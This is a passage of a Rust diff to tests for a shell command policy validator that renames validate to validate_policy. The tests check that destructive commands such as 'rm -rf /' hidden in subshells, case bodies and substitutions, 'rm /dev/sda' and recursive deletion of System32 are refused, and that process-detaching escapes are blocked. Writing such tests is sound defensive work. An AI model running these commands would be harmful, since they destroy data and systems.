+            validate_policy(cmd),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
@@ -1292,7 +1302,7 @@ anything `safe` here
 EOF
 rm -rf /";
         assert!(matches!(
-            validate(cmd),
+            validate_policy(cmd),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
@@ -1308,7 +1318,7 @@ rm -rf /";
             "Write-Output $env:TEMP",
             r"Copy-Item $env:TEMP\a.txt $env:TEMP\b.txt",
         ] {
-            assert!(validate(cmd).is_ok(), "must not be refused: {cmd}");
+            assert!(validate_policy(cmd).is_ok(), "must not be refused: {cmd}");
         }
     }
 
@@ -1318,15 +1328,15 @@ rm -rf /";
         // protected path is still refused whether the path is literal or a
         // variable read.
         assert!(matches!(
-            validate("Remove-Item C:\\Windows\\System32 -Recurse -Force"),
+            validate_policy("Remove-Item C:\\Windows\\System32 -Recurse -Force"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("Remove-Item $env:SystemRoot -Recurse -Force"),
+            validate_policy("Remove-Item $env:SystemRoot -Recurse -Force"),
             Err(ShellPolicyError::UnexpandedReference(_))
         ));
         assert!(matches!(
-            validate("Get-ChildItem; rm -rf /"),
+            validate_policy("Get-ChildItem; rm -rf /"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
@@ -1343,19 +1353,19 @@ mod utf8_regression {
     #[test]
     fn subshell_with_multibyte_still_blocked() {
         assert!(matches!(
-            validate("(→a) (rm -rf /)"),
+            validate_policy("(→a) (rm -rf /)"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("echo → (rm -rf /)"),
+            validate_policy("echo → (rm -rf /)"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("(rm -rf /) →"),
+            validate_policy("(rm -rf /) →"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("{ →; rm -rf /; }"),
+            validate_policy("{ →; rm -rf /; }"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
@@ -1363,69 +1373,69 @@ mod utf8_regression {
     #[test]
     fn case_body_with_multibyte_still_blocked() {
         assert!(matches!(
-            validate("case $X in →) rm -rf / ;; esac"),
+            validate_policy("case $X in →) rm -rf / ;; esac"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
-        assert!(validate("case $X in a) rm -rf 📦 ;; b) echo done ;; esac").is_ok());
-        assert!(validate("case $X in →) echo ok ;; esac").is_ok());
+        assert!(validate_policy("case $X in a) rm -rf 📦 ;; b) echo done ;; esac").is_ok());
+        assert!(validate_policy("case $X in →) echo ok ;; esac").is_ok());
     }
 
     #[test]
     fn substitution_with_multibyte_does_not_panic() {
-        assert!(validate("echo $(→a)").is_ok());
-        assert!(validate("echo $(📦✨)").is_ok());
-        assert!(validate("echo `→→→`").is_ok());
+        assert!(validate_policy("echo $(→a)").is_ok());
+        assert!(validate_policy("echo $(📦✨)").is_ok());
+        assert!(validate_policy("echo `→→→`").is_ok());
         assert!(matches!(
-            validate("echo $(→; rm -rf /)"),
+            validate_policy("echo $(→; rm -rf /)"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
 
     #[test]
     fn device_operand_with_multibyte_does_not_panic() {
-        assert!(validate("rm /dev/s→").is_ok());
-        assert!(validate("rm /dev/h→").is_ok());
-        assert!(validate("rm /dev/nvme📦").is_ok());
+        assert!(validate_policy("rm /dev/s→").is_ok());
+        assert!(validate_policy("rm /dev/h→").is_ok());
+        assert!(validate_policy("rm /dev/nvme📦").is_ok());
         assert!(matches!(
-            validate("rm /dev/sda"),
+            validate_policy("rm /dev/sda"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("rm /dev/nvme0n1"),
+            validate_policy("rm /dev/nvme0n1"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
 
     #[test]
     fn benign_multibyte_commands_pass() {
-        assert!(validate("echo → 📦 ✨").is_ok());
-        assert!(validate("echo \"→→→\"").is_ok());
-        assert!(validate("echo 你好 world").is_ok());
-        assert!(validate("echo →; echo 📦; echo →").is_ok());
-        assert!(validate("echo $(→) && echo 📦").is_ok());
-        assert!(validate("ls → && cat 📦").is_ok());
+        assert!(validate_policy("echo → 📦 ✨").is_ok());
+        assert!(validate_policy("echo \"→→→\"").is_ok());
+        assert!(validate_policy("echo 你好 world").is_ok());
+        assert!(validate_policy("echo →; echo 📦; echo →").is_ok());
+        assert!(validate_policy("echo $(→) && echo 📦").is_ok());
+        assert!(validate_policy("ls → && cat 📦").is_ok());
     }
 
     #[test]
     fn multibyte_neighbor_of_delimiters_still_correct() {
-        assert!(validate("echo →{rm").is_ok());
-        assert!(validate("echo 📦{x").is_ok());
+        assert!(validate_policy("echo →{rm").is_ok());
+        assert!(validate_policy("echo 📦{x").is_ok());
         assert!(matches!(
-            validate("{ rm -rf / →; }"),
+            validate_policy("{ rm -rf / →; }"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("→ (rm -rf /)"),
+            validate_policy("→ (rm -rf /)"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
         assert!(matches!(
-            validate("echo →$(rm -rf /)"),
+            validate_policy("echo →$(rm -rf /)"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
-        assert!(validate("echo →(x").is_ok());
-        assert!(validate("case $X in a) echo ok ;; esac").is_ok());
+        assert!(validate_policy("echo →(x").is_ok());
+        assert!(validate_policy("case $X in a) echo ok ;; esac").is_ok());
         assert!(matches!(
-            validate("case $X in →in) rm -rf / ;; esac"),
+            validate_policy("case $X in →in) rm -rf / ;; esac"),
             Err(ShellPolicyError::ProtectedRoot(_, _))
         ));
     }
@@ -1488,9 +1498,7 @@ mod orphaned_grandchild_tests {
             ),
         )
         .await
-        .expect(
-            "run_async must return promptly when a grandchild holds the pipes open",
-        );
+        .expect("run_async must return promptly when a grandchild holds the pipes open");
         let out = res.unwrap();
         assert_eq!(out.exit_code, 0);
         assert!(out.stdout.contains("START"), "stdout: {:?}", out.stdout);
@@ -1592,7 +1600,7 @@ mod orphaned_grandchild_tests {
             "sleep 1 && /usr/bin/setsid cat x",
         ];
         for cmd in cmds {
-            let res = validate(cmd);
+            let res = validate_policy(cmd);
             assert!(res.is_err(), "expected refusal for detached escape: {cmd}");
             let msg = res.unwrap_err().to_string();
             for needle in [
@@ -1621,7 +1629,7 @@ mod orphaned_grandchild_tests {
             "echo 'disown this' > notes.txt",
             "cargo test disown",
         ] {
-            assert!(validate(cmd).is_ok(), "false positive on '{cmd}'");
+            assert!(validate_policy(cmd).is_ok(), "false positive on '{cmd}'");
         }
     }
 }
